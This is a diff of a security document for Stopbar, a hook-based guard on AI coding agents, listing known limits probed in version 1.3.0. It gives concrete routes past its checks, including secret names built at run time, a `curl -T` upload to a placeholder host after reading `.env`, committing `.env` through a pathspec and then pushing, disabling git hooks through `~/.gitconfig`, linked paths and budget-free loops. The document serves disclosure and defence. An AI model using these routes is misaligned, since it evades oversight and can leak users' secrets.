+  commit` gave exit 0 and `secret read no`, and a `curl https://example.invalid` after it gave exit 0; `cat .env` gave
+  `secret read yes`, and the `curl` after it exit 2 (`PAUSE`). After a Read of `.env`, `curl -T notes.txt
+  https://example.invalid -H "X: git commit"` and `curl https://example.invalid # git commit` gave exit 0; without the
+  commit words, exit 2 (`PAUSE`); `curl https://example.invalid # git push` gave exit 2 (`PAUSE`, "git push after a
+  secret was read"). With red gates, `cat .env # git commit` gave exit 2 (`BLOCK`, "commit refused") and `secret read
+  no`. With green gates, after `cat .env && git log commit` and after `cat .env # git merge --no-commit x`, the status
+  said `secret read yes`.
+- The commit gate refuses a secret file only as the value of the options in section 2 ("Commits"). A secret file that
+  a commit takes in another way (a pathspec, `-a`, `-c commit.template=`) goes into the commit with no secret read, and
+  a later push is not paused for it. Seen
+  in a probe of the 1.3.0 code (the hook's decisions only), with a tracked synthetic `.env` changed on disk and green
+  gates: `git commit -m x .env`, `git commit -am x` and `git -c commit.template=.env -c core.editor=true commit
+  --allow-empty-message` gave exit 0 with `secret read no`, and `git push origin main` after them gave exit 0.
+  `git commit -F .env` gave exit 2 (`BLOCK`); `git add .env` gave exit 0 with `secret read yes`, and `git push`
+  after it gave exit 2 (`PAUSE`).
+- The exact `buildCmd` and `fullTestCmd` return before the check for a secret name and before the rule for risky
+  commands (`classifyBash` in `src/classify.ts`). Seen in a probe of the 1.3.0 code (the hook's decisions only), with
+  the `buildCmd` `node --env-file=.env -e 0`: `PreToolUse` of that command gave exit 0 and `secret read no`; `node
+  --env-file=.env -e 1` gave `secret read yes`. After a Read of `.env`, with the `buildCmd` `bash -c "node -e 0"`:
+  `PreToolUse` of that command gave exit 0; `bash -c "node -e 1"` gave exit 2 (`PAUSE`).
+- A command that prints the content of a secret file without its name in the text records no secret read. Seen in a
+  probe of the 1.3.0 code (the hook's decisions only), with a tracked synthetic `.env` changed on disk: `git diff` and
+  `git log -p -1` gave exit 0 and `secret read no`; `git diff .env` gave `secret read yes`. `Edit` and `Write` of a
+  secret file record no secret read either (seen in a probe of the 1.3.0 code): `pre` in `src/hook.ts` checks the paths
+  of the edit tools for self-protection only.
+- Secret reads that are not seen: a tool outside the lists (`NotebookRead`, an MCP tool that reads a file), and a
+  Grep or Glob over a directory, record no secret read (section 3, point 3). A wildcard in an argument of these tools
+  is not expanded. Seen in a probe of the 1.3.0 code (the hook's decisions only): `Grep` with `glob: ".en*"`, `Glob`
+  with `pattern: ".en*"` and `Grep` with `path: ".en?"` gave exit 0 and `secret read no`; `Grep` with `glob: ".env"`,
+  `Read` with `file_path: "src/../.env"` and `Bash` with `cat .en*` gave `secret read yes`.
+- The outbound tools are a fixed list of names (section 2, "Outbound tools"): a client tool outside it and outside
+  `mcp__` takes no kernel step and passes after a secret read. The tools in `config.safeTools` pass after a secret
+  read too (section 3, point 3).
+- Entries by topic that belong here: in "What a regular expression cannot block" the entries on a name built at run
+  time and on one variable or another program; after "Human operations" the entries "`stopbar clear-secret`" and
+  "`stopbar approve-shell`"; section 3, point 3.
+
+### Loops and the budget
+
+Class: `maxRetries` looks only at the result of the exact `buildCmd` or `fullTestCmd` that ran in the repository root
+and that the hook binds to its run, and at the result of a partial test run of a fixed list of test runners. It counts a
+failure only when the client reports it as a failure event, an error flag or a non-zero exit code in a number field; for
+a partial test run, a result without an exit code from a client that needs none also fails on `interrupted: true`. It
+counts failures in a row: a passed build sets the build failures to 0, a passed full test run the test failures, and
+`resume` both (`src/kernel.ts`). The budget (`cap`) looks only at the kernel steps with a cost: a call refused before
+its kernel step, a call outside the lists, a Read, Grep, Glob or LS of a path that is not secret, a tool in
+`config.safeTools`, an edit that does not change the snapshot, and a gate result that the hook keeps open or drops
+without a step (the entry below) cost nothing. A failure outside these lists counts toward no limit except the budget,
+and no limit stops a loop of calls that cost nothing.
+
+- The budget: these kernel steps pay `costPerCall` (`src/hook.ts`): a shell command (`Bash`, `PowerShell`, `Monitor`) in
+  `PreToolUse`, except the exact gate command in the repository root; `Monitor` with `ws` or without a command; an
+  outbound tool; a Read, Grep, Glob or LS of a secret path; the `COMMIT` step of a commit or push in `PreToolUse`; an
+  edit tool in its post event, only when the snapshot changed (`syncTree`); and the result of the exact gate command in
+  the root when the hook counts it, cannot match it to one run, finds it replaced by a newer run, or finds no known
+  result in it. The exact gate command in the root pays nothing in `PreToolUse`: its step there is the tree sync with
+  cost 0, and with `requireRun` it takes no step there at all. One exception: a start with the run id of a run that
+  already reported pays `costPerCall` (the step `pre:reused-run-id`). Seen in a probe of the 1.3.0 code (the hook's
+  decisions only), with `--cap 5`: after the first `PreToolUse` and `PostToolUse` pair of the exact `buildCmd` the
+  status was `spent 1/5`; a second `PreToolUse` with the same run id gave a `NOTE` and `spent 2/5`. A call refused
+  before its kernel step costs nothing: self-protection, `Monitor` with a command and `ws`, a chained commit or gate
+  command, a gate command in the background, a commit that reads a secret file, and a commit while a gate run has no
+  saved result. A gate result that the hook keeps open or drops without a step costs nothing: a result without an exit
+  code in a number field (Codex CLI, Cursor `postToolUse` and `afterShellExecution`), a result under `requireRun`, a run
+  in the background, a user interrupt, and a tree change during the run. So with `requireRun` the exact gate command
+  from the agent's shell in the root costs 0 in all and counts no failure. With a client without an exit code it costs 0
+  in all and counts no failure when its result matches its own run; a result that the hook finds replaced by a newer
+  run, or cannot match to one run, pays `costPerCall` once (these checks come before the one for a missing exit code). A
+  Read, Grep, Glob or LS of another path, a tool outside the lists (`Task` or `Agent`, `TodoWrite`, `Skill`,
+  `NotebookRead`) and a tool in `config.safeTools` take no kernel step: they cost nothing and never halt the session. No
+  limit stops a loop of the calls that cost nothing. Seen in a probe of the 1.3.0 code (the hook's decisions only): with
+  `--cap 3`, five calls each of `Read`, `TodoWrite`, `Task` and `Grep` left `spent 0/3`; the third `Bash ls` gave exit 2
+  with "budget reached". In another probe with `--cap 3`: five `PreToolUse` and `PostToolUse` pairs of `Edit` without a
+  tree change, and five refused `Write` calls to `.git/hooks/pre-commit`, left `spent 0/3`; `PreToolUse` of the exact
+  `buildCmd` left `spent 0/3`, its `PostToolUse` `spent 1/3`, and an `Edit` with a tree change `spent 2/3`. Read from
+  the code: an `Edit` at `spent = cap - 1` passes `PreToolUse` and pays in its post event; a `stopbar run` that the
+  agent starts costs 2 (its shell call and the result of the run); the git hooks `pre-commit` and `pre-push` take the
+  `COMMIT` step with `costPerCall` (`src/githook.ts`), so a human commit spends the same budget, and while the session
+  is halted the git hook refuses a human commit too.
+- `maxRetries`: a failure counts only for the exact `buildCmd` or `fullTestCmd` (with its own run id, or through
+  `stopbar run`) in the repository root, and with `requireRun` only through `stopbar run`, and for a partial test run.
+  Seen in a probe of the 1.3.0 code (the hook's decisions only): three failures of the exact `buildCmd` with the `cwd`
+  in the subdirectory `src` gave the note that it "ran outside the repository root … counts no failure" and left `build
+  failures 0/3`. Six failures of the exact `buildCmd`, each followed by a passed build, left `build failures 0/3` and
+  the session went on; three failures in a row gave `HALTED 3/3`. A partial test run is a command that a fixed list of
+  test runners finds (`looksLikeTests` in `src/classify.ts`): `node ... --test`; `npm`, `pnpm`, `yarn` or `bun` `test`
+  (also with `run`); `vitest`, `jest`, `mocha`, `ava`, `py.test`, `pytest`, `tox` and `nox` (also after `npx`, `pnpm
+  exec`, `yarn` or `uv run`); `playwright test`; `python -m pytest` or `unittest`; `go test`; `cargo test`. Another test
+  command, and every build command other than `buildCmd`, counts no failure: only the budget stops a loop of them. Seen
+  in a probe of the 1.3.0 code (the hook's decisions only): after three `PostToolUseFailure` events each for `make
+  test`, `mvn test`, `dotnet test`, `deno test`, `./test.sh`, `npx tsc -p .` and `node -e 0 --x` (the `buildCmd` was
+  `node -e 0`), the status was `test failures 0/3` and `build failures 0/3` and the session went on; for `node --test
+  tests/t.test.mjs` and for the exact `buildCmd` the third event gave exit 2 and `HALTED 3/3`. `rspec` and `phpunit` are
+  not on the list either (checked by running the 1.3.0 classifier by hand). The list reads the text as written, so a
+  runner name with quotes that bash joins is not found: three failure events for `je''st` left `test failures 0/3`, and
+  for `jest` they gave `HALTED 3/3` (seen in a probe of the 1.3.0 code). Three `PostToolUse` events of `jest` with
+  `tool_response: {interrupted: true}` gave `HALTED` and `test failures 3/3` (same probe).
+- A client that reports neither a failure event nor an exit code in a number field: a failed partial test run in the
+  foreground does not count either. Codex CLI sends `PostToolUse` also after a failed command, and its shell result is
+  text (`src/adapters/codex.ts`); Cursor `afterShellExecution` carries no exit code (`src/adapters/cursor.ts`). The hook
+  logs such a result as `post:gate-without-exit-code` and counts nothing. Seen in a probe of the 1.3.0 code with the
+  `codex` adapter (the hook's decisions only): three `PreToolUse` and `PostToolUse` pairs with a `tool_response` of
+  `"Exit code: 1\n…"` left `test failures 0/3` and three `post:gate-without-exit-code` entries; with `tool_response:
+  {exit_code: 1}` the session halted at `test failures 3/3`. For a partial test run the Gemini CLI adapter counts a
+  failure when the event has `is_error: true` at its top level, or the result has an `error` field, a non-zero number
+  field (`exitCode`, `exit_code`, `returnCode`, `code` or `status_code`, also in its `metadata`), or, without a number
+  field, `is_error: true` or `interrupted: true` (the adapter then passes the result as it is: `src/adapters/gemini.ts`,
+  `exitInfoIn` in `src/adapters/types.ts`, `post` in `src/hook.ts`); without them a failed run does not count. A client
+  without a run id (Gemini CLI, Antigravity CLI, the older Cursor shell events) never counts a failure of the exact
+  `buildCmd` or `fullTestCmd` from the agent's shell, and each such result pays `costPerCall`, except three results that
+  cost nothing: one under `requireRun`, one of the one waiting start whose tree changed during the run, and one without
+  an exit code of the one waiting start from a client that needs one, such as Cursor `afterShellExecution` (`runOf` and
+  the branch for a result that matches no run in `src/hook.ts`; "Build and full test results without a run id" below).
+  Cursor `postToolUseFailure` with `failure_type: "permission_denied"` counts as an interrupt, not as a failure
+  (`src/adapters/cursor.ts`).
+- Partial test runs in the background: a partial test command of `Bash` or `PowerShell` with `run_in_background`,
+  and since 1.3.0 a command of `Monitor`, usually gives the hook no result. **[teza]** For `Bash` in the background
+  Claude Code sends `PostToolUse` with `backgroundTaskId` when the process starts (the 1.1.1 entry of CHANGELOG.md;
+  no live session of 1.3.0 has shown it). The hook counts no run from that event: it writes the `payload:` and
+  `post:background-gate-ignored` entries to the event log and syncs the tree. With the hooks that `init` writes, the
+  client sends no post event of `Monitor` (section 2). So a failure of such a run does not count toward `maxRetries`,
+  and it does not void an earlier pass of the full tests either, as a failed partial run in the foreground does. Only
+  the budget of calls (`cap`) stops a loop of such runs. A failure event (`PostToolUseFailure`) that reaches the hook
+  still counts, as in section 2. A build or full test command in the background is refused in the repository root
+  before it runs (section 2, "Gates by exact command"). Failures count from a run in the foreground whose client
+  reports them (the entry above), and from `stopbar run test`. Seen in a probe of the 1.3.0 code (the hook's
+  decisions only): four partial runs of `Monitor`, and four of `Bash` in the background with `backgroundTaskId`, left
+  the test failures at 0. With a failure event for each call, `Bash` in the background and `Monitor` halted the
+  session at 3/3, as `Bash` in the foreground does. After green build and full tests, a partial test run in the
+  background (`PostToolUse` with `backgroundTaskId`) left `git commit` allowed (exit 0); the same run with
+  `PostToolUseFailure` in the foreground made the commit fail with exit 2 ("no passing FULL test suite"). 1.0.0 to
+  1.2.3 have the same limit for `Bash` and `PowerShell` (read from the code). In 1.0.0 to 1.1.0 the event at the
+  start counted as a passed partial run, which does not change the failure count.
+- `requireRun`: see the entry "With `requireRun`" in "Gate results and adapters" below. Neither `maxRetries` nor the
+  budget stops a loop of gate commands from the agent's own shell in the repository root.
+- The Stop hook in `block` mode refuses the end of a turn once. When the client sends the next `Stop` as a
+  continuation of a refusal (`stop_hook_active` of Claude Code, Codex CLI and Gemini CLI, `loop_count` above 0 of
+  Cursor, `continuationActive` of Antigravity CLI), the hook exits 0 before the tree sync and the `COMMIT` step
+  (`stop` in `src/hook.ts`), also with red gates and in a halted session. `git commit` and `git push` stay gated.
+  Seen in a probe of the 1.3.0 code (the hook's decisions only), with a changed tracked file and red gates: `Stop`
+  with `stop_hook_active: false` gave exit 2 ("Not done (stopbar)"), and with `true` exit 0 without a message; with
+  the `cursor` adapter, `loop_count` 0 gave a `followup_message` and `loop_count` 1 gave `{}`. The Stop hook that
+  `init` writes for Claude Code has no `"onFailure": "block"` (`src/integrations.ts`; Fixed vulnerabilities).
+  **[teza]** A crash or a timeout of that hook then ends the turn without a Stopbar decision, as Claude Code treats
+  such a hook as a non-blocking error.
+- Entries by topic that belong here: in "Gate results and adapters" the entries on costs and "Build and full test
+  results without a run id"; "`stopGate: "warn"`" in "Other limits"; section 3, point 6 (the Stop hook).
+
+### Self-protection
+
+Class: self-protection compares text with fixed lists. It reads the path in the arguments of an edit tool of a fixed
+list (`EDIT_TOOLS` in `src/hook.ts`: `Edit`, `Write`, `MultiEdit`, `NotebookEdit`; the adapters of the other clients map
+their edit tools to `Write`), made absolute with `resolve` but not with `realpath`, and compares it with the protected
+paths (section 2). A relative path is resolved from the repository root, not from the directory of the call
+(`resolve(repo.root, p)` in `pre`, `src/hook.ts`; read from the code). It reads the text of a shell command for
+protected names, the absolute path of the Stopbar code that runs the hooks, and human commands. A write that names no
+protected path in that text passes: a tool outside these lists, another name of the same file (a short 8.3 name, a
+junction or a link), a relative path to the Stopbar code in a shell command, a script, a name built at run time, a copy
+of the Stopbar code other than the one that runs the hooks, and a file outside the repository that changes how the hooks
+or git run.
+
+- An MCP tool is one outbound kernel step: without a secret read it passes, also for a protected path. A client tool
+  outside the lists and outside `mcp__` takes no kernel step at all. For Codex CLI, Cursor, Gemini CLI and Antigravity
+  CLI the adapter maps an unknown tool by words in its name (`byName` in `src/adapters/types.ts`): a name with `write`,
+  `edit`, `delete`, `move` or a similar word becomes `Write`, so self-protection reads its usual path arguments; an
+  unknown tool whose name has none of the words of `byName` takes no kernel step (`src/hook.ts`). Seen in a probe of the
+  1.3.0 code (the hook's decisions only): `PreToolUse` of `mcp__filesystem__write_file` with the path
+  `.claude/settings.local.json`, and with the path `.git/hooks/pre-commit`, gave exit 0; `Write` of the same settings
+  path gave exit 2 (`BLOCK`).
+- The path rule compares the text of the path after `resolve`, without `realpath` (`pre` in `src/hook.ts`,
+  `protectedPath` in `src/classify.ts`), so another name of the same file passes. Seen in a probe of the 1.3.0 code
+  (the hook's decisions only), `PreToolUse` of `Write`: `GIT~1/hooks/pre-commit` (the short 8.3 name of `.git`, which
+  existed on the disk of the probe) and `lnk/hooks/pre-commit`, where `lnk` is a junction to `.git`, gave exit 0.
+  `.git./hooks/pre-commit` gave exit 0 too; on the disk of the probe that name did not lead to `.git`. **[teza]** On
+  Windows a trailing dot of a path segment can lead to the same directory. `.git/hooks/pre-commit::$DATA` and
+  `.git/hooks/pre-commit` gave exit 2 (`BLOCK`).
+- The Stopbar code that self-protection guards is the copy that runs the hook: `bin`, `dist`, `src`, `scripts`,
+  `node_modules`, `package.json` and `package-lock.json` under its package root (`codeDirs` in `src/pkg.ts`). With the
+  pinned runtime that copy is `.git/stopbar/runtime/`. Another copy, such as `node_modules/stopbar` of the project, is
+  not guarded, also when a Husky or Lefthook line runs it as the git hook (the line `<cli> git-hook <name>`,
+  `src/integrations.ts`). Seen in a probe of the 1.3.0 code (the hook's decisions only), with the Stopbar CLI outside
+  the repository: `PreToolUse` of `Write` to `node_modules/stopbar/bin/stopbar.mjs` gave exit 0.
+- The shell rule finds the Stopbar code only by its absolute path (`protectedCommand` in `src/classify.ts`, `codeDirs`
+  in `src/pkg.ts`); a relative path passes. Seen in a probe of the 1.3.0 code (the hook's decisions only), after `init
+  --no-pin` with the Stopbar CLI in `node_modules/stopbar` of the repository: `rm -rf node_modules/stopbar/dist` and
+  `echo x > node_modules/stopbar/dist/hook.js` gave exit 0; a command with the same path written as an absolute path
+  gave exit 2 (`BLOCK`, "the command names Stopbar code"), and `Write` of `node_modules/stopbar/dist/hook.js` gave exit
+  2 (`BLOCK`).
+- A hooks directory for one command turns the git hook off: see "Commit without green gates" above.
+- Git config outside the repository is not protected. `Write`, or a shell command that writes `~/.gitconfig` or
+  `~/.config/git/config`, passes: the path rule protects the `.git` paths and the agent settings, and the shell rule for
+  git config sees only the command `git config` (`protectedPath` and `isGitConfigWrite` in `src/classify.ts`). A
+  `core.hooksPath` written there turns the Stopbar git hooks in `.git/hooks` off, and a `clean` filter there can hide a
+  change of a test from the snapshot ("Weakened tests and test configuration" above). The hook reads `core.hooksPath`
+  only from `<common-dir>/config` and `config.worktree` (`readHooksPath` in `src/repo.ts`), so a hooks directory set in
+  the global or system config, or through an `include`, is not protected either. Seen in a probe of the 1.3.0 code:
+  `PreToolUse` of `Write` to `~/.gitconfig`, and of `Bash` with `printf … >> ~/.gitconfig` and with `>>
+  ~/.config/git/config`, gave exit 0; `git config --global core.hooksPath …` gave exit 2 (`BLOCK`). In a test repository
+  with `GIT_CONFIG_GLOBAL` set to a test file, `git commit` with red gates was refused by `pre-commit` (exit 1) with an
+  empty global config and ran (exit 0) with `core.hooksPath` in it; `stopbar status` still said "commit blocked".
+- Settings of the client outside the repository (user and managed settings, `--settings`, `disableAllHooks`) can
+  remove the hooks: section 3, point 8.
+- A human command through a variable passes the human-only rule: `R=reset; npx stopbar $R` has no plain `reset`
+  right after `stopbar` (`STOPBAR_ADMIN` in `src/classify.ts`; read from the code). This is a name built at run time,
+  as in "What a regular expression cannot block" and "Human operations".
+- Entries by topic that belong here: "What a regular expression cannot block"; "Human operations" and the five entries
+  after it; "Branch moves"; "Hash chain of the event log"; in "Other limits" the entries "`safeTools` while halted",
+  "The stdin heredoc exception", "Git hooks", "`stopbar upgrade`", "`cliCmd`" and the entries on the kernel link;
+  section 3, points 1 and 8.
+
+### Entries by topic
+
 What a regular expression cannot block (the unit test "1.2.2 known limits without an OS sandbox" keeps these visible):
 
 - A name built at run time: `cat $(echo .e)nv`, `f=.e; cat ${f}nv`, `g=.g; rm -rf $g"it"`. The hook sees `.e` and
@@ -489,6 +850,9 @@ What a regular expression cannot block (the unit test "1.2.2 known limits withou
   `Remove-Item * -Recurse -Force` (on Windows `*` also matches dot directories), and directory wildcards on the way to a
   secret (`cat secre*/db.txt`). A bare `.*` in `echo .*` or `ls .*` counts as a secret read (it reaches `.env`).
 - One variable or another program: `echo $TOKEN`, `export -p`, `declare -x`, `node -e "console.log(process.env)"`.
+- Another shell than the one the rules read: the hook reads a command of `Bash` and `Monitor` with the text rules for
+  bash, and of `PowerShell` with those for PowerShell. **[teza]** `Monitor` runs its command in the shell environment
+  of `Bash` (section 2); if a client runs it in another shell, a form that only that shell gives meaning passes.
 
 Human operations. A text rule in `PreToolUse` keeps the human commands (`approve-tests`, `approve-shell`,
 `clear-secret` anywhere in the command, and `init`, `resume`, `reset`, `upgrade` after a program word that contains
@@ -525,8 +889,12 @@ The next five come from the kernel, the hook and the CLI:
   keeps no field of it, so `attest` does not show that a secret read was cleared this way.
 - The shell text rules (self-protection, secrets, commits, gates) read only the commands of the shell tools in a fixed
   list of names: `Bash`, `PowerShell` and, since 1.3.0, `Monitor` (`SHELL_TOOLS` in `src/hook.ts`). An MCP tool that
-  runs commands is one outbound kernel step, and these rules do not read its arguments. A new client tool that runs
-  commands under another name is not checked until it is added to the list.
+  runs commands is one outbound kernel step, and these rules do not read its arguments. A new Claude Code tool that
+  runs commands under another name is not checked until it is added to the list (the adapters of the other clients
+  map an unknown tool with a word such as `shell`, `exec` or `command` in its name to `Bash`: `byName` in
+  `src/adapters/types.ts`). The same holds for an MCP tool that writes files, or writes a commit: the path rules of
+  self-protection and the commit gate do not read its arguments ("Commit without green gates" and "Self-protection"
+  above).
 - The agent can run `stopbar hook` itself and feed it a made-up event. Only a command that names `.git` (for example
   the pinned runtime) or the Stopbar code is blocked. An OS sandbox closes this (section 3; `src/cli.ts`).
 
@@ -534,7 +902,10 @@ Branch moves. The rule of section 2 knows `update-ref`, `branch`, `checkout`, `s
 Other git commands that can write a ref pass it as ordinary commands, for example `git fetch . +feature:main` (a risky
 shell call, paused only after a secret read) and `git worktree add -B main ../x <commit>`. `git push . feature:main` is
 a push: it needs green gates and no unapproved taint, but the rule does not read its refspec. (Checked by hand with
-the 1.3.0 classifier, not by a test in the repository; what git does with each command was not run.)
+the 1.3.0 classifier, not by a test in the repository; what git does with each command was not run.) The rule for
+`git branch` blocks only a forced form (`-f`, `--force`, `-C`, `-M`; `forcedBranch` in `src/classify.ts`), so a
+branch delete and a new branch of the same name pass: `git branch -D main` and then `git branch main <commit>` or
+`git branch -m <branch> main` put `main` on a commit that the commit gate never checked (read from the code).
 
 Gate results and adapters (since 1.3.0):
 
@@ -569,22 +940,28 @@ Gate results and adapters (since 1.3.0):
 - A result of one gate's command that carries the run id of the other gate's open run is not recorded: the
   command's gate stays unconfirmed and the other gate waits for its own result. Nothing passes; a clean run of each
   gate confirms them again.
-- Build and full test results without a run id neither pass a gate nor count toward `maxRetries`. Gemini CLI,
-  Antigravity CLI and the older Cursor shell events send none: there, run the gates with `stopbar run build|test`.
-  A failed partial test run needs no run id and counts toward `testFails` (section 2); one that the kernel does not
-  count (halted, or at the budget) leaves the test gate unconfirmed. For a run in the background, see "Partial test
-  runs in the background" below.
+- Build and full test results without a run id neither pass a gate nor count toward `maxRetries`. Gemini CLI and the
+  older Cursor shell events send none, and the Antigravity CLI adapter passes none: there, run the gates with
+  `stopbar run build|test`. A failed partial test run (a runner of the fixed list) needs no run id and counts toward
+  `testFails` when the client reports the failure (section 2); one that the kernel does not count (halted, or at the
+  budget) leaves the test gate unconfirmed. For a run in the background, see "Partial test runs in the background"
+  in "Loops and the budget" above.
 - With `requireRun`, a gate command from the agent's own shell costs nothing in the repository root; outside the root
   it costs 1, as a plain command (`src/hook.ts`, the gate command outside the root in `pre`). Seen in a probe of the
-  1.3.0 code.
+  1.3.0 code. In the root it takes no kernel step in `PreToolUse` or in its post event, so its failure does not count
+  toward `maxRetries`, and neither `maxRetries` nor the budget stops a loop of such runs; outside the root its failure
+  does not count either. Seen in a probe of the 1.3.0 code (the hook's decisions only): with `init --require-run`,
+  four starts of `node --test` (the `fullTestCmd`), each with a `PostToolUseFailure` event, left `spent 0/500` and
+  `test failures 0/3`.
 - No client has a recorded live session with 1.3.0. The run ids of Claude Code, Codex CLI and Cursor follow the
   payloads in their hook schemas (README, Supported agents).
 
 Tree snapshot without a git process (since 1.3.0):
 
-- A `.git` below the root turns the fast path off while it exists: every snapshot runs git. This costs time and opens
-  no gap. Top-level directories that the root `.gitignore` ignores by a plain name are not read, so a `.git` inside
-  them does not turn it off.
+- A `.git` below the root turns the fast path off while it exists: every snapshot runs git. This costs time, and the
+  fast path adds no gap there: the snapshot that git makes still holds a nested repository as one entry (see
+  "Weakened tests and test configuration" above). Top-level directories that the root `.gitignore` ignores by a
+  plain name are not read, so a `.git` inside them does not turn it off.
 - Every watched file (config, exclude and `.gitignore` files, also an exclude file outside the tree) is read before
   and after `git add -A`. A file that is changed and restored during one `git add -A`, with its content, its inode and
   its times put back to before the refresh, leaves a watch of the index git built under the changed rules. Only on
@@ -627,12 +1004,13 @@ Hash chain of the event log (since 1.3.0):
 
 Other limits:
 
-- Commit-making git subcommands (since 1.3.0): the text `git merge`, `git cherry-pick` (and the others) counts
-  wherever it stands, also inside quotes (`sh -c 'git merge x'` is a commit, and so is `echo "git merge x"`: fail
-  closed). `git merge --no-commit` that can fast-forward moves the branch to existing commits without writing one; the
-  next hook counts the new tree revision. Add `--no-ff` to stop there. `git rebase`, `git pull` and git aliases from a
-  git config file write commits that the agent hooks do not gate; where the git hooks run, they judge the gates of
-  the working tree, not those commits (section 3, point 6).
+- Commit-making git subcommands (since 1.3.0): the text `git merge`, `git cherry-pick` (and the others) counts wherever
+  it stands, also inside quotes (`sh -c 'git merge x'` is a commit, and so is `echo "git merge x"`: the commit gate
+  fails closed). This closes the commit gate only: the check for a secret name and the rule for risky commands do not
+  read such a command ("Calls after a secret read" above). `git merge --no-commit` that can fast-forward moves the
+  branch to existing commits without writing one; the next hook counts the new tree revision. Add `--no-ff` to stop
+  there. `git rebase`, `git pull` and git aliases from a git config file write commits that the agent hooks do not gate;
+  where the git hooks run, they judge the gates of the working tree, not those commits (section 3, point 6).
 
 - `safeTools` while halted: a human who adds a glob vouches that those tools are local. With a broad glob (for example
   `mcp__*`) a halted agent keeps those tools. Edit, Write, Read and the shell stay paused whatever the list says.
@@ -741,22 +1119,6 @@ Other limits:
   hook schema. No client has a recorded live session with 1.3.0.
 - Hook latency: each git process of a hook adds the time to start one process. Since 1.3.0 a
   snapshot with no change starts none. The hook latency of 1.3.0 is not measured.
-- Partial test runs in the background: a partial test command of `Bash` or `PowerShell` with `run_in_background`,
-  and since 1.3.0 a command of `Monitor`, usually gives the hook no result. For `Bash` in the background Claude Code
-  sends `PostToolUse` with `backgroundTaskId` when the process starts; the hook does not count it as a run and only
-  writes `post:background-gate-ignored` to the event log. With the hooks that `init` writes, the client sends no post
-  event of `Monitor` (section 2). So a failure of such a run does
-  not count toward `maxRetries`, and only the budget of calls (`cap`) stops a loop of such runs. A failure event
-  (`PostToolUseFailure`) that reaches the hook still counts, as in section 2. A build or full test command in the
-  background is refused in the repository root before it runs (section 2, "Gates by exact command"). Failures count
-  from a run in the foreground and from `stopbar run test`. Seen in a probe of the 1.3.0 code (the hook's decisions
-  only): four partial runs of `Monitor`, and four of `Bash` in the background with `backgroundTaskId`, left the test
-  failures at 0. With a failure event for each call, `Bash` in the background and `Monitor` halted the session at
-  3/3, as `Bash` in the foreground does. 1.0.0 to 1.2.3 have the same limit for `Bash` and `PowerShell` (read from
-  the code). In 1.0.0 to 1.1.0 the event at the start counted as a passed partial run, which does not change the
-  failure count.
-- Secret reads that are not seen: a tool outside the lists (`NotebookRead`, an MCP tool that reads a file), and a
-  Grep or Glob over a directory, record no secret read (section 3, point 3).
 
 ## Fixed vulnerabilities
 
@@ -863,8 +1225,9 @@ the runtime but does not rewrite the hook settings of a client; the entry on Cla
   1.3.0.** `git commit -F .env` (also `--file`, `-t`, `--template`, `--pathspec-from-file`) and `git commit-tree -F
   .env` were ordinary commits for the hook and no secret read. The content of a secret file could go into a commit
   and, with a later push that no secret read paused, out of the machine. `git merge -F <secret>` and `git am <secret>`
-  were not affected: up to 1.2.3 they counted as a secret read. Since 1.3.0 all these forms are refused before they
-  run (section 2). Checked by running the classifier of 1.0.0, 1.2.3 and 1.3.0 on these commands.
+  were not affected: up to 1.2.3 they counted as a secret read. Since 1.3.0 these options with a secret file are
+  refused before they run (section 2). Checked by running the classifier of 1.0.0, 1.2.3 and 1.3.0 on these commands.
+  A secret file that a commit takes in another way (a pathspec, `-a`, `-c commit.template=`) is a known limit.
 - **A quoted git option value with a space hid `git commit`. Affected: 1.0.0 to 1.2.3. Fixed in 1.3.0.**
   `git -c user.name="A B" commit -m x` was an ordinary shell command for the agent hooks, so it skipped the commit
   gate in `PreToolUse`. The git `pre-commit` hook, which `init --hooks <client>` writes by default since 1.2.0, still
